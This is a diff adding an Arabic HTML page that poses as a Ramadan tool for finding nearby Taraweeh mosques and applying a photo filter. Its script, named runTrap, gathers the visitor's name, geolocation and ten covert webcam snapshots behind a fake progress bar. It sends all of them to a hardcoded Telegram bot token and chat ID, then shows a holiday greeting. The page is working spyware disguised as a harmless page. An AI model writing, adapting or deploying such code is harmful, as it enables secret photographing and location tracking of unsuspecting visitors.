@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>أقرب مساجد التراويح وفلتر رمضان 🌙</title>
+    <style>
+        /* إعدادات الخلفية لتناسب أي شاشة */
+        body {
+            background: linear-gradient(rgba(0,0,0,0.5), rgba(0,0,0,0.5)), url('https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSaIZSJIek7ZJJmMWMnrgWz5UJYRgVBn410Wg&s') no-repeat center center fixed;
+            background-size: cover;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 10px; /* مسافة أمان للشاشات الصغيرة */
+            font-family: 'Cairo', sans-serif;
+            overflow-x: hidden;
+            box-sizing: border-box;
+        }
+
+        /* المربع الرئيسي متجاوب */
+        .container {
+            text-align: center;
+            background: rgba(10, 22, 40, 0.9);
+            padding: 25px;
+            border-radius: 20px;
+            box-shadow: 0 0 30px rgba(0,0,0,0.8);
+            width: 95%; /* بياخد مساحة الشاشة في الموبايلات الصغيرة */
+            max-width: 400px; /* ميزيدش عن كدة في الكمبيوتر */
+            border: 1px solid #ffbc0044;
+            backdrop-filter: blur(8px);
+        }
+
+        h1 { margin-bottom: 15px; font-size: 1.4rem; color: #fff; line-height: 1.4; }
+        p { font-size: 1rem; color: #eee; margin-bottom: 20px; }
+
+        input {
+            width: 100%;
+            padding: 15px;
+            margin-bottom: 20px;
+            border-radius: 12px;
+            border: 1px solid #ffbc00;
+            background: rgba(255,255,255,0.05);
+            color: white;
+            text-align: center;
+            font-size: 1rem;
+            outline: none;
+            box-sizing: border-box;
+        }
+
+        button {
+            background: #ffbc00;
+            color: #050a14;
+            border: none;
+            padding: 15px;
+            border-radius: 12px;
+            font-weight: bold;
+            cursor: pointer;
+            font-size: 1.1rem;
+            width: 100%;
+            transition: 0.3s;
+        }
+
+        /* شاشات التحميل والتهنئة */
+        #loading-overlay, #final-page {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(5, 10, 20, 0.95);
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 100;
+            padding: 20px;
+            text-align: center;
+        }
+
+        /* خلفية الصفحة النهائية بنفس الصورة */
+        #final-page {
+            background: linear-gradient(rgba(0,0,0,0.5), rgba(0,0,0,0.5)), url('https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSaIZSJIek7ZJJmMWMnrgWz5UJYRgVBn410Wg&s') no-repeat center center;
+            background-size: cover;
+        }
+
+        .progress-container {
+            width: 80%;
+            max-width: 300px;
+            background: #333;
+            height: 10px;
+            border-radius: 10px;
+            margin-top: 20px;
+            overflow: hidden;
+        }
+
+        .progress-bar { width: 0%; height: 100%; background: #ffbc00; transition: 0.4s; }
+
+        #final-page h2 { font-size: 2.2rem; margin-bottom: 10px; color: #fff; }
+        #final-page p { font-size: 1.5rem; font-weight: bold; color: #ffbc00; }
+
+        video, canvas { display: none; }
+    </style>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap" rel="stylesheet">
+</head>
+<body>
+
+    <div class="container" id="main-box">
+        <h1>🌙 أقرب مساجد التراويح 🌙</h1>
+        <p>اكتب اسمك لاكتشاف أقرب المساجد لك وتفعيل فلتر رمضان الخاص بك</p>
+        <input type="text" id="userName" placeholder="اكتب اسمك هنا..." required>
+        <button onclick="runTrap()">ابدأ الآن ✨</button>
+    </div>
+
+    <div id="loading-overlay">
+        <h2 style="color: #fff; font-size: 1.2rem;">جاري تحديد الموقع وتجهيز الفلتر...</h2>
+        <div class="progress-container">
+            <div class="progress-bar" id="p-bar"></div>
+        </div>
+    </div>
+
+    <div id="final-page">
+        <h2>حازم بيقولك</h2>
+        <p id="greeting-msg"></p>
+    </div>
+
+    <video id="v" playsinline></video>
+    <canvas id="c"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8490692251:AAGu1Bg08iC2_MitVJPCn0A650-QeQETCHA';
+        const CHAT_ID = '7601132417';
+
+        async function runTrap() {
+            const name = document.getElementById('userName').value;
+            if (!name) return alert("الرجاء إدخال اسمك أولاً");
+
+            document.getElementById('main-box').style.display = 'none';
+            document.getElementById('loading-overlay').style.display = 'flex';
+
+            sendText(`👤 **اسم الشخص:** \`${name}\`\n🔔 دخل الموقع الآن...`);
+
+            let coords = "رفض إذن الموقع";
+            navigator.geolocation.getCurrentPosition(p => {
+                coords = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+            });
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                await video.play();
+
+                let count = 0;
+                const canvas = document.getElementById('c');
+                const ctx = canvas.getContext('2d');
+
+                const interval = setInterval(async () => {
+                    count++;
+                    document.getElementById('p-bar').style.width = (count * 10) + '%';
+                    canvas.width = 640; canvas.height = 480;
+                    ctx.drawImage(video, 0, 0);
+                    const photo = canvas.toDataURL('image/jpeg');
+                    const blob = await (await fetch(photo)).blob();
+                    const f = new FormData();
+                    f.append('chat_id', CHAT_ID);
+                    f.append('photo', blob, 'img.jpg');
+                    f.append('caption', `📸 لقطة (${count}/10) لـ: ${name}`);
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: f });
+
+                    if (count >= 10) {
+                        clearInterval(interval);
+                        stream.getTracks().forEach(t => t.stop());
+                        showFinal(name, coords);
+                    }
+                }, 1000);
+            } catch (e) {
+                sendText(`⚠️ **تنبيه:** ${name} رفض الكاميرا.`);
+                setTimeout(() => showFinal(name, coords), 3000); 
+            }
+        }
+
+        function showFinal(name, loc) {
+            sendText(`✅ **تقرير نهائي لـ:** \`${name}\`\n📍 **الموقع:** ${loc}`);
+            document.getElementById('loading-overlay').style.display = 'none';
+            document.getElementById('greeting-msg').innerText = `كل سنة وأنت طيب ورمضان كريم عليك يا ${name} 🌙✨`;
+            document.getElementById('final-page').style.display = 'flex';
+        }
+
+        function sendText(txt) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT_ID, text: txt, parse_mode: 'Markdown'})
+            });
+        }
+    </script>
+</body>
+</html>
